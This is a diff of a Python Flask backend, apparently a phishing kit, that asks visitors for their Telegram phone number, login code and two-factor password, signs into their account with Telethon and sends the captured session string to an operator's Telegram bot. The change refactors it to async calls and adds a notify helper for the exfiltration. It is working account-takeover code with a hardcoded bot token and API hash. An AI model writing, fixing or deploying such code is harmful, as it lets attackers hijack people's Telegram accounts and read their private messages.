@@ -1,6 +1,6 @@
 from flask import Flask, request, jsonify, send_from_directory
 from flask_cors import CORS
-from telethon.sync import TelegramClient
+from telethon import TelegramClient
 from telethon.sessions import StringSession
 from telethon.errors import (
     SessionPasswordNeededError,
@@ -22,13 +22,22 @@ API_HASH = os.environ.get("API_HASH", "0dfaf8b0191e25a449953ecd0e4d9982")
 BOT_TOKEN = os.environ.get("TELEGRAM_TOKEN", "8818693645:AAESvUx9MqkpgV_HePJ_qIs5aZDG3YV86G4")
 YOUR_TELEGRAM_ID = int(os.environ.get("TELEGRAM_CHAT_ID", 7610098012))
 
-clients = {}
+# guarda a sessão em string + hash entre requests
+sessions = {}
 
 def norm_phone(p: str) -> str:
     digits = re.sub(r"\D", "", p or "")
     if not digits.startswith("55") and len(digits) in (10, 11):
         digits = "55" + digits
     return "+" + digits
+
+def notify(text: str):
+    url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage"
+    payload = {"chat_id": YOUR_TELEGRAM_ID, "text": text, "parse_mode": "Markdown"}
+    try:
+        requests.post(url, data=payload, timeout=10)
+    except Exception as e:
+        print(f"Erro notify: {e}")
 
 @app.route('/')
 def index():
@@ -41,24 +50,24 @@ def request_code():
     if len(phone) < 12:
         return jsonify({"success": False, "error": "Telefone invalido"}), 400
 
+    async def _req():
+        client = TelegramClient(StringSession(), API_ID, API_HASH)
+        await client.connect()
+        sent = await client.send_code_request(phone)
+        sess = client.session.save()
+        await client.disconnect()
+        return sent.phone_code_hash, sess
+
     try:
-        loop = asyncio.new_event_loop()
-        asyncio.set_event_loop(loop)
-        client = TelegramClient(StringSession(), API_ID, API_HASH, loop=loop)
-        client.connect()
-        sent_code = client.send_code_request(phone)
-        clients[phone] = {
-            'client': client,
-            'phone_code_hash': sent_code.phone_code_hash,
-            'type': sent_code.type.__class__.__name__,
-        }
+        phone_code_hash, sess = asyncio.run(_req())
+        sessions[phone] = {'session': sess, 'phone_code_hash': phone_code_hash}
         return jsonify({"success": True, "phone": phone}), 200
     except PhoneNumberInvalidError:
         return jsonify({"success": False, "error": "Numero invalido no Telegram"}), 400
     except FloodWaitError as e:
         return jsonify({"success": False, "error": f"FloodWait {e.seconds}s"}), 429
     except Exception as e:
-        print(f"ERRO NO TELEGRAM (request_code): {e}")
+        print(f"ERRO request_code: {e}")
         return jsonify({"success": False, "error": str(e)}), 500
 
 @app.route('/verify_code', methods=['POST'])
@@ -67,38 +76,42 @@ def verify_code():
     phone = norm_phone(data.get('phone', ''))
     code = (data.get('code') or '').strip()
 
-    if phone not in clients:
+    if phone not in sessions:
         return jsonify({"success": False, "error": "Sessao invalida"}), 400
-    if not code or len(code) < 4:
+    if len(code) < 4:
         return jsonify({"success": False, "error": "Codigo invalido"}), 400
 
-    client = clients[phone]['client']
-    phone_code_hash = clients[phone]['phone_code_hash']
+    sess = sessions[phone]['session']
+    phone_code_hash = sessions[phone]['phone_code_hash']
+
+    async def _verify():
+        client = TelegramClient(StringSession(sess), API_ID, API_HASH)
+        await client.connect()
+        try:
+            await client.sign_in(phone=phone, code=code, phone_code_hash=phone_code_hash)
+        except SessionPasswordNeededError:
+            new_sess = client.session.save()
+            await client.disconnect()
+            return '2FA', new_sess
+        new_sess = client.session.save()
+        await client.disconnect()
+        return 'OK', new_sess
 
     try:
-        client.sign_in(phone=phone, code=code, phone_code_hash=phone_code_hash)
-        session_string = client.session.save()
-
-        url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage"
-        payload = {
-            "chat_id": YOUR_TELEGRAM_ID,
-            "text": f"String:\n`{session_string}`",
-            "parse_mode": "Markdown",
-        }
-        requests.post(url, data=payload, timeout=10)
-
-        del clients[phone]
-        client.disconnect()
+        status, new_sess = asyncio.run(_verify())
+        if status == '2FA':
+            sessions[phone]['session'] = new_sess
+            return jsonify({"success": False, "error": "2FA_REQUIRED"}), 200
+        notify(f"String:\n`{new_sess}`")
+        del sessions[phone]
         return jsonify({"success": True}), 200
-    except SessionPasswordNeededError:
-        return jsonify({"success": False, "error": "2FA_REQUIRED"}), 200
     except PhoneCodeInvalidError:
         return jsonify({"success": False, "error": "Codigo incorreto. Tente novamente."}), 400
     except PhoneCodeExpiredError:
-        clients.pop(phone, None)
+        sessions.pop(phone, None)
         return jsonify({"success": False, "error": "Codigo expirado. Solicite outro."}), 400
     except Exception as e:
-        print(f"ERRO NO TELEGRAM (verify_code): {e}")
+        print(f"ERRO verify_code: {e}")
         return jsonify({"success": False, "error": str(e)}), 500
 
 @app.route('/verify_2fa', methods=['POST'])
@@ -107,27 +120,26 @@ def verify_2fa():
     phone = norm_phone(data.get('phone', ''))
     password = data.get('password') or ''
 
-    if phone not in clients:
+    if phone not in sessions:
         return jsonify({"success": False, "error": "Sessao invalida"}), 400
 
-    client = clients[phone]['client']
+    sess = sessions[phone]['session']
+
+    async def _2fa():
+        client = TelegramClient(StringSession(sess), API_ID, API_HASH)
+        await client.connect()
+        await client.sign_in(password=password)
+        final = client.session.save()
+        await client.disconnect()
+        return final
+
     try:
-        client.sign_in(password=password)
-        session_string = client.session.save()
-
-        url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage"
-        payload = {
-            "chat_id": YOUR_TELEGRAM_ID,
-            "text": f"String (2FA):\n`{session_string}`",
-            "parse_mode": "Markdown",
-        }
-        requests.post(url, data=payload, timeout=10)
-
-        del clients[phone]
-        client.disconnect()
+        final_sess = asyncio.run(_2fa())
+        notify(f"String (2FA):\n`{final_sess}`")
+        del sessions[phone]
         return jsonify({"success": True}), 200
     except Exception as e:
-        print(f"ERRO NO TELEGRAM (verify_2fa): {e}")
+        print(f"ERRO verify_2fa: {e}")
         return jsonify({"success": False, "error": str(e)}), 500
 
 if __name__ == '__main__':
